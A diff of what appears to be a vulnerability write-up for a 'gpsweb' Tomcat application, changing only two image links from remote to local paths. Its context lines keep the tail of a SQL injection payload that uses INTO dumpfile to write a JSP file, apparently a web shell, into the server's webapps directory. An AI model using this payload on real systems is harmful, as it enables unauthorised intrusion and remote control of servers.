@@ -21,6 +21,6 @@ INTO dumpfile '../../tomcat/webapps/gpsweb/allgods.jsp' FROM user_session a
 WHERE '1 '='1 &type=3&map_id=4&install_place=5&check_item=6&create_time=7&update_time=8
 ```
 
-![image-20240626220451434](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202406262204554.png)
+![image-20240626220451434](images/eLu9z202406262204554.png)
 
-![image-20240626220720642](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202406262207750.png)
+![image-20240626220720642](images/1ULE9202406262207750.png)
